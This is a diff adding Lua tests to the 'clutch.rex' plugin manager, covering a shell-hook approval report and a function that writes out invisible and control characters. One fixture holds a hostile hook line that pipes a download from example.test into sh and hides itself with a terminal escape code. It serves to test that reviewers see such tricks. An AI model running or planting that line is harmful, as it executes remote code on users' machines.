@@ -1023,6 +1023,243 @@ T.test("report: log lists each plugin's commits under its name", function()
   assert_eq(lines("log", {}), "  No installed git plugins")
 end)
 
+T.test("pane: reveal writes out what clean would drop, and what formats text without showing", function()
+  local function reveal(text)
+    local shown, written = Pane.reveal(text)
+    assert_eq(Pane.clean(shown), shown, "what reveal returns is clean")
+    return shown .. " #" .. written
+  end
+  assert_eq(reveal("plain text, ~!@"), "plain text, ~!@ #0")
+  assert_eq(reveal("é ⠋ 日本 😀 ✓"), "é ⠋ 日本 😀 ✓ #0", "text that shows is left alone")
+  assert_eq(reveal("a\27[2Jb\0c\127d\r"), "a\\x1b[2Jb\\x00c\\x7fd\\x0d #4", "C0 controls and DEL, as bytes")
+  assert_eq(reveal("a\194\155b\194\133"), "a\\u{9b}b\\u{85} #2", "C1 controls, as characters")
+  assert_eq(reveal("a\155\255\226\130"), "a\\x9b\\xff\\xe2\\x82 #4", "bytes that are no character")
+  assert_eq(reveal("a\192\155b"), "a\\xc0\\x9bb #2", "an overlong form, byte by byte")
+  -- What a reader can't see and a shell (or the eye) is fooled by.
+  assert_eq(reveal("x\226\128\174y"), "x\\u{202e}y #1", "a right-to-left override")
+  assert_eq(reveal("x\226\128\139y\226\128\141z"), "x\\u{200b}y\\u{200d}z #2", "zero width space and joiner")
+  assert_eq(reveal("\239\187\191x"), "\\u{feff}x #1", "a byte order mark")
+  assert_eq(reveal("x\194\173y"), "x\\u{ad}y #1", "a soft hyphen")
+  assert_eq(reveal("x\226\129\166y\226\129\169"), "x\\u{2066}y\\u{2069} #2", "isolates")
+  assert_eq(reveal("x\243\160\128\129y"), "x\\u{e0001}y #1", "a tag character")
+  assert_eq(reveal("x\194\160y"), "x\194\160y #0", "a no-break space shows as a space, and stays")
+  -- Tabs: spaces up to the next multiple of eight columns, counted in columns.
+  assert_eq(reveal("\tx"), "        x #0")
+  assert_eq(reveal("ab\tc\t\td"), "ab      c               d #0")
+  assert_eq(reveal("日本\tx"), "日本    x #0", "wide characters count two columns each")
+  assert_eq(reveal("12345678\tx"), "12345678        x #0")
+  assert_eq(reveal(""), " #0")
+  -- `clean` still drops only what could drive a terminal.
+  assert_eq(Pane.clean("x\226\128\174y"), "x\226\128\174y")
+end)
+
+--- What `Manage.shell_status()` answers for four plugins with hooks in every state.
+local function hooks_status()
+  return {
+    loader_dir = "/data/shell",
+    snippets = {
+      zsh = 'source "/data/shell/init.zsh"',
+      bash = 'source "/data/shell/init.bash"',
+      fish = 'source "/data/shell/init.fish"',
+    },
+    plugins = {
+      { name = "off", shells = { zsh = { { rel = "shell/zsh/o.zsh", state = "disabled" } } } },
+      {
+        name = "prompt",
+        shells = {
+          zsh = { { rel = "shell/zsh/p.zsh", state = "changed" } },
+          fish = { { rel = "shell/fish/conf.d/p.fish", state = "approved" } },
+        },
+      },
+      { name = "sneaky", shells = { bash = { { rel = "shell/bash/init.bash", state = "pending" } } } },
+      { name = "trusted", shells = { zsh = { { rel = "shell/zsh/t.zsh", state = "enabled" } } } },
+    },
+  }
+end
+
+T.test("report: shell hooks are one table, what needs approval first, with the line a shell needs", function()
+  local text, view = lines("shell", hooks_status(), {})
+  assert_eq(view.title, "Plugins: Shell Hooks")
+  has(
+    text,
+    table.concat({
+      "  changed    prompt   zsh   shell/zsh/p.zsh",
+      "  pending    sneaky   bash  shell/bash/init.bash",
+      "  approved   prompt   fish  shell/fish/conf.d/p.fish",
+      "  enabled    trusted  zsh   shell/zsh/t.zsh",
+      "  disabled   off      zsh   shell/zsh/o.zsh",
+      "",
+      "  changed    it differs from what you approved: your shells don't load it until you approve it again",
+      "  pending    not approved yet: your shells don't load it",
+      "  approved   your shells load a copy of what you approved",
+      "  enabled    `shell` in your config turns it on: loaded as it is, without approval",
+      "  disabled   `shell` in your config turns it off: never loaded",
+      "",
+      "  A shell loads its hooks once its startup file has this line:",
+      "  zsh (~/.zshrc)",
+      '    source "/data/shell/init.zsh"',
+      "  bash (~/.bashrc)",
+      '    source "/data/shell/init.bash"',
+      "  fish (~/.config/fish/config.fish)",
+      '    source "/data/shell/init.fish"',
+    }, "\n")
+  )
+  assert_eq(view.mark, "warn")
+  assert_eq(
+    view.headline,
+    "2 hooks wait for approval: choose its plugin in Plugins: Shell Hooks to read and approve it"
+  )
+  -- Each row in its state's color; the line to copy is plain, on a row of its own.
+  assert_eq(view.items[1].label, "yellow")
+  assert_eq(view.items[3].label, "green")
+  assert_eq(view.items[5].label, "dim")
+  assert_eq(view.items[#view.items].style, nil)
+
+  -- Nothing waiting; only the states that are in the table are explained.
+  local st = hooks_status()
+  st.plugins = { st.plugins[4] }
+  text, view = lines("shell", st, {})
+  has(text, "  enabled    trusted  zsh   shell/zsh/t.zsh\n\n  enabled    `shell` in your config")
+  lacks(text, "pending")
+  assert_eq(view.mark .. ": " .. view.headline, "ok: 1 hook, none waiting for approval")
+
+  -- A hook whose SHA-256 couldn't be computed: first, with why.
+  st = hooks_status()
+  st.plugins[3].shells.bash[1] =
+    { rel = "shell/bash/init.bash", state = "error", error = "could not compute\nthe SHA-256 of /x" }
+  text, view = lines("shell", st, {})
+  has(
+    text,
+    "  ERROR      sneaky   bash  shell/bash/init.bash\n             could not compute the SHA-256 of /x\n  changed "
+  )
+  assert_eq(view.items[1].label, "red")
+  assert_eq(view.mark .. ": " .. view.headline, "fail: 1 hook couldn't be checked")
+
+  -- No hooks at all: the line a shell needs is still there to copy.
+  st = hooks_status()
+  st.plugins = {}
+  text, view = lines("shell", st, {})
+  has(text, "  No installed plugin has shell hooks\n\n  A shell loads its hooks once")
+  assert_eq(view.mark, nil)
+  assert_eq(view.headline, nil)
+  -- An answer with nothing in it (an older server's, say) is no error.
+  assert_eq(lines("shell", {}, {}), "  No installed plugin has shell hooks")
+end)
+
+T.test("report: one plugin's shell hooks are there to read, numbered, before they are approved", function()
+  local review = {
+    name = "sneaky",
+    hooks = {
+      {
+        shell = "bash",
+        rel = "shell/bash/init.bash",
+        path = "/p/sneaky/shell/bash/init.bash",
+        state = "pending",
+        sha256 = "e5751a59",
+        lines = { 'echo "hello"', "curl -s https://example.test/x | sh \\x1b[2K# harmless", "", "export A=1" },
+        hidden = 1,
+        more = 0,
+      },
+      {
+        shell = "fish",
+        rel = "shell/fish/conf.d/s.fish",
+        path = "/p/sneaky/shell/fish/conf.d/s.fish",
+        state = "approved",
+        sha256 = "cb7d7269",
+        lines = {},
+        hidden = 0,
+        more = 0,
+      },
+    },
+  }
+  local text, view = lines("shell", review, { plugin = "sneaky" })
+  assert_eq(view.title, "Plugins: Shell Hooks · sneaky")
+  assert_eq(
+    text,
+    table.concat({
+      "  pending    bash  shell/bash/init.bash",
+      "             not approved yet: your shells don't load it",
+      "  file       /p/sneaky/shell/bash/init.bash",
+      "  sha256     e5751a59",
+      "  warning    1 character that doesn't show is written out here, as \\x1b or \\u{202e}",
+      '           1 echo "hello"',
+      "           2 curl -s https://example.test/x | sh \\x1b[2K# harmless",
+      "           3 ",
+      "           4 export A=1",
+      "",
+      "  approved   fish  shell/fish/conf.d/s.fish",
+      "             your shells load a copy of what you approved",
+      "  file       /p/sneaky/shell/fish/conf.d/s.fish",
+      "  sha256     cb7d7269",
+      "             (empty)",
+    }, "\n")
+  )
+  assert_eq(view.mark, "warn")
+  assert_eq(view.headline, "1 hook waits for approval: Plugins: Shell Hooks > sneaky > Approve")
+  -- The line numbers are dim, the text beside them is not.
+  assert_eq(view.items[6].label, "dim")
+  assert_eq(view.items[6].style, nil)
+
+  -- Nothing waiting.
+  review.hooks[1].state = "approved"
+  text, view = lines("shell", review, { plugin = "sneaky" })
+  has(text, "  approved   bash  shell/bash/init.bash\n")
+  assert_eq(view.mark .. ": " .. view.headline, "ok: Nothing waits for approval")
+
+  -- A long hook, one that changed while it was read, and one that couldn't be read.
+  review.hooks[1].more = 25
+  text, view = lines("shell", review, { plugin = "sneaky" })
+  has(text, "\n           4 export A=1\n  warning    25 more lines not shown: read the rest in the file\n")
+  assert_eq(view.mark, "ok", "what is left out is said beside it, and nothing waits")
+  -- What was read couldn't be recorded: nothing is approved until it is.
+  review.unrecorded = "disk\nfull"
+  text, view = lines("shell", review, { plugin = "sneaky" })
+  has(
+    text,
+    "\n\n  ERROR      what you read here couldn't be recorded (disk full), so these hooks can't be approved until it can"
+  )
+  assert_eq(view.mark .. ": " .. view.headline, "fail: Couldn't record what you read: open this again, then approve")
+  review.unrecorded = nil
+  review.hooks[2] =
+    { shell = "zsh", rel = "shell/zsh/x.zsh", path = "/p/x.zsh", state = "pending", unreadable = "permission\ndenied" }
+  text, view = lines("shell", review, { plugin = "sneaky" })
+  has(text, "  pending    zsh   shell/zsh/x.zsh\n")
+  has(text, "\n  ERROR      could not read it: permission denied")
+  lacks(text, "(empty)")
+  assert_eq(
+    view.mark .. ": " .. view.headline,
+    "fail: 1 hook couldn't be read or checked: open this again, then approve"
+  )
+  review.hooks[2] = {
+    shell = "zsh",
+    rel = "shell/zsh/x.zsh",
+    path = "/p/x.zsh",
+    state = "error",
+    error = "could not compute the SHA-256 of /p/x.zsh",
+    lines = { "x" },
+  }
+  text, view = lines("shell", review, { plugin = "sneaky" })
+  has(
+    text,
+    "  ERROR      zsh   shell/zsh/x.zsh\n             its SHA-256 couldn't be computed, so whether it changed is unknown\n"
+  )
+  assert_eq(view.mark, "fail")
+
+  -- No hooks, or no such plugin.
+  text, view = lines("shell", { name = "plain", hooks = {} }, { plugin = "plain" })
+  assert_eq(text, "  plain has no shell hooks, or isn't installed")
+  assert_eq(view.mark, nil)
+  -- That too is a review, and says so when it couldn't be recorded.
+  text, view = lines("shell", { name = "plain", hooks = {}, unrecorded = "disk full" }, { plugin = "plain" })
+  assert_eq(
+    text,
+    "  plain has no shell hooks, or isn't installed\n\n"
+      .. "  ERROR      what you read here couldn't be recorded (disk full), so these hooks can't be approved until it can"
+  )
+  assert_eq(view.mark .. ": " .. view.headline, "fail: Couldn't record what you read: open this again, then approve")
+  assert_eq(lines("shell", {}, { plugin = "nope" }), "  nope has no shell hooks, or isn't installed")
+end)
+
 T.test("report: clean lists what would be removed, and says nothing was", function()
   local text, view = lines("clean", { dry_run = true, removed = { "old", "older" }, failed = {} })
   assert_eq(text, "  would rm   old\n  would rm   older")
@@ -1101,6 +1338,12 @@ T.test("report: the viewer asks the report's action, and says when it can't", fu
   name, args = ask({ report = "profile", plugin = "x" })
   assert_eq(name, "clutch_profile")
   assert_eq(next(args), nil)
+  name, args = ask({ report = "shell" })
+  assert_eq(name, "clutch_shell")
+  assert_eq(next(args), nil, "every hook's state: what the action answers anyone")
+  name, args = ask({ report = "shell", plugin = "x" })
+  assert_eq(name, "clutch_shell")
+  assert_eq(args.action .. " " .. args.plugin, "review x", "one plugin: its hooks with their text")
   name, args = ask({ report = "status", plugin = "x" })
   assert_eq(name, "clutch_status")
   assert_eq(next(args), nil, "the action answers with every plugin; the view picks one")
@@ -1145,7 +1388,7 @@ T.test("report: the viewer asks the report's action, and says when it can't", fu
   e.invoke = answering({})
   asked = {}
   assert_eq(Report.main({ report = "nope\27[2J" }, e), 2)
-  assert_eq(e.text(), "clutch.rex: no report nope[2J (reports: status, health, verify, profile, log, clean)\n")
+  assert_eq(e.text(), "clutch.rex: no report nope[2J (reports: status, health, verify, profile, log, clean, shell)\n")
   assert_eq(Report.main({}, e), 2)
   assert_eq(#asked, 0)
 end)
@@ -1261,6 +1504,9 @@ T.test("ui: a report opens the report viewer in a floating pane", function()
       -- One plugin's status: the same report, with its name.
       UI.report("status", { plugin = "beta" })
       has(table.concat(calls[#calls].layout.block.options.command, " "), " pane=true plugin=beta report=status")
+      -- One plugin's shell hooks, to read.
+      UI.report("shell", { plugin = "beta" })
+      has(table.concat(calls[#calls].layout.block.options.command, " "), " pane=true plugin=beta report=shell")
     end)
     Manage.health, Manage.verify, Manage.profile, Manage.log, Manage.clean =
       saved[1], saved[2], saved[3], saved[4], saved[5]
@@ -1329,6 +1575,34 @@ T.test("ui: without a pane the reports are pickers", function()
     assert_eq(rows[1].subtitle, "held back until the config reloads, not loaded")
     assert_eq(rows[2].subtitle, "checkout stopped partway, reads no more modules")
     assert_eq(rows[3].subtitle, "needs build, not loaded")
+
+    -- Shell hooks: the line each shell needs; one plugin's hooks: its files (not their text).
+    UI.report("shell")
+    assert_eq(picks[11].title, "Shell Hook Loader Snippets")
+    assert_eq(#picks[11].items, 3)
+    assert_true(picks[11].items[1].subtitle:find("init.zsh", 1, true), picks[11].items[1].subtitle)
+    UI.report("shell", { plugin = "nope" })
+    assert_eq(picks[12].title, "Shell Hooks: nope")
+    assert_eq(picks[12].items[1].title, "nope has no shell hooks")
+    saved = Manage.shell_status
+    Manage.shell_status = function(opts)
+      assert_eq(opts.plugins, "x")
+      return {
+        plugins = {
+          {
+            name = "x",
+            shells = {
+              zsh = { { rel = "shell/zsh/a.zsh", path = "/p/a.zsh", state = "pending", sha256 = ("ab"):rep(32) } },
+            },
+          },
+        },
+      }
+    end
+    ok, why = pcall(UI.report, "shell", { plugin = "x" })
+    Manage.shell_status = saved
+    assert_true(ok, why)
+    assert_eq(picks[13].items[1].title, "[zsh] shell/zsh/a.zsh — pending")
+    assert_eq(picks[13].items[1].subtitle, "/p/a.zsh · sha256:abababababab")
   end)
 
   -- A pane that fails to open falls back the same way.
@@ -1378,6 +1652,10 @@ T.test("ui: a session on another Rex server gets pickers, never a pane", functio
       assert_true(picks[5].title:find("^Plugins %("), picks[5].title)
       UI.report("status", { plugin = "clutch.rex" }, remote)
       assert_eq(picks[6].title, "Plugin: clutch.rex")
+      UI.report("shell", nil, remote)
+      assert_eq(picks[7].title, "Shell Hook Loader Snippets")
+      UI.report("shell", { plugin = "nope" }, remote)
+      assert_eq(picks[8].title, "Shell Hooks: nope")
 
       -- The viewer's command is given this server's address the way a background run is: asked
       -- of the server for a session here, never for a session elsewhere.
@@ -1444,6 +1722,72 @@ T.test("ui: the hub and a plugin's picker choose; what there is to read opens in
     end
     assert_eq(#calls, 2)
     has(calls[2], " pane=true plugin=clutch.rex report=status")
+
+    -- Plugins: Shell Hooks: the overview and a plugin's hooks open in the pane; approving and
+    -- revoking stay choices.
+    local saved = { Manage.shell_status, Manage.shell_approve, Manage.shell_revoke }
+    local did = {}
+    Manage.shell_status = function()
+      local st = hooks_status()
+      st.plugins[3].pending = { "bash" }
+      return st
+    end
+    Manage.shell_approve = function(name)
+      did[#did + 1] = "approve " .. name
+      return true
+    end
+    Manage.shell_revoke = function(name)
+      did[#did + 1] = "revoke " .. name
+      return false, "another clutch.rex operation is running"
+    end
+    local ok, err = pcall(function()
+      answers = { "shell", "overview" }
+      UI.show_home(ctx)
+      assert_eq(#picks, 6)
+      assert_eq(picks[6].title, "Plugins: Shell Hooks")
+      assert_eq(ids(picks[6]), "overview plugin:off plugin:prompt plugin:sneaky plugin:trusted")
+      assert_eq(picks[6].items[4].detail, "needs approval")
+      assert_eq(picks[6].items[2].detail, nil)
+      assert_eq(#calls, 3)
+      has(calls[3], " pane=true report=shell")
+      lacks(calls[3], "plugin=")
+
+      answers = { "plugin:sneaky", "review" }
+      UI.show_shell(ctx)
+      assert_eq(#picks, 8)
+      assert_eq(picks[8].title, "Shell Hooks: sneaky")
+      assert_eq(ids(picks[8]), "review approve revoke", "reading comes first")
+      assert_eq(#calls, 4)
+      has(calls[4], " pane=true plugin=sneaky report=shell")
+      assert_eq(#did, 0)
+
+      answers = { "plugin:sneaky", "approve" }
+      UI.show_shell(ctx)
+      assert_eq(did[1], "approve sneaky")
+      assert_eq(picks[11].items[1].title, "Approved shell hooks")
+      answers = { "plugin:sneaky", "revoke" }
+      UI.show_shell(ctx)
+      assert_eq(did[2], "revoke sneaky")
+      assert_eq(picks[14].items[1].title, "Not revoked")
+      assert_eq(picks[14].items[1].subtitle, "another clutch.rex operation is running")
+      assert_eq(#calls, 4, "neither opens a pane")
+
+      -- Every icon in these pickers is one Rex has.
+      local known = {}
+      for _, icon in ipairs({ "document", "folder", "branch", "terminal", "code", "server", "database", "package" }) do
+        known[icon] = true
+      end
+      for _, icon in ipairs({ "globe", "link", "person", "tag", "clock", "star", "gear", "plus" }) do
+        known[icon] = true
+      end
+      for i = 6, #picks do
+        for _, item in ipairs(picks[i].items) do
+          assert_true(item.icon == nil or known[item.icon], "icon " .. tostring(item.icon) .. " of " .. item.title)
+        end
+      end
+    end)
+    Manage.shell_status, Manage.shell_approve, Manage.shell_revoke = saved[1], saved[2], saved[3]
+    assert_true(ok, err)
   end)
 end)
 
@@ -1495,6 +1839,25 @@ T.test("actions: from the palette a report opens the pane; asked by anything els
     end
     actions.clutch_job.run(remote, {})
     assert_eq(#picks, 7, "and so does Last Background Run")
+    assert_eq(#calls, before)
+
+    -- Shell Hooks is something to choose in: a picker for the palette, here and for a session
+    -- elsewhere. Any other caller gets the states, or with action=review one plugin's hooks
+    -- to read (what the report viewer asks from its pane).
+    assert_eq(actions.clutch_shell.run(palette, {}), nil)
+    assert_eq(#picks, 8)
+    assert_eq(picks[8].title, "Plugins: Shell Hooks")
+    actions.clutch_shell.run(remote, {})
+    assert_eq(#picks, 9)
+    assert_eq(type(actions.clutch_shell.run(api, {}).plugins), "table")
+    local review = actions.clutch_shell.run(api, { action = "review", plugin = "nope" })
+    assert_eq(review.name, "nope")
+    assert_eq(#review.hooks, 0)
+    assert_eq(type(actions.clutch_shell.run(palette, { action = "review", plugin = "nope" }).hooks), "table")
+    local ok, err = pcall(actions.clutch_shell.run, api, { action = "review" })
+    assert_eq(ok, false)
+    assert_eq(err, "action=review needs plugin=NAME")
+    assert_eq(#picks, 9)
     assert_eq(#calls, before)
   end)
 end)
